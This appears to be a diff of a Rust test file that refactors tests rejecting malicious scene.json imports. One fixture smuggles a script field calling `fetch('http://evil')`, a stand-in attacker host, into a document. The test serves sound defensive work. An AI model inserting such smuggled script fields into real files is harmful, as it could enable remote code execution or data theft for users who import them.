@@ -536,6 +536,9 @@ fn hosts_without_scene_program_v1_report_feature_unknown_and_offer_the_fallback(
 // SDK-014: hand-crafted malicious scene.json fixtures through the real import
 // ---------------------------------------------------------------------------------------------
 
+/// A named whole-document edit.
+type Mutation = (&'static str, fn(&mut Value));
+
 /// A scene document with `edit` applied to the whole tree (the other helpers edit a program).
 fn tamper_document(scene: &[u8], edit: impl FnOnce(&mut Value)) -> Vec<u8> {
     let mut document: Value = serde_json::from_slice(scene).unwrap();
@@ -578,7 +581,7 @@ fn assert_rejected_without_partial_activation(
 #[test]
 fn smuggled_executable_fields_are_rejected_at_import_with_typed_errors() {
     // SEC-007: no source text, script, shader or command field may ride along, at any level.
-    let cases: [(&str, fn(&mut Value)); 5] = [
+    let cases: [Mutation; 5] = [
         ("script-top", |d| {
             d["script"] = json!("fetch('http://evil')")
         }),
@@ -609,7 +612,7 @@ fn smuggled_executable_fields_are_rejected_at_import_with_typed_errors() {
 
 #[test]
 fn type_confused_and_out_of_range_documents_are_rejected_at_import() {
-    let cases: [(&str, fn(&mut Value)); 6] = [
+    let cases: [Mutation; 6] = [
         ("seed-string", |d| d["seed"] = json!("not a number")),
         ("version-future", |d| d["scene_version"] = json!("9.9")),
         ("output-wrong-type", |d| d["output"] = json!(7)),
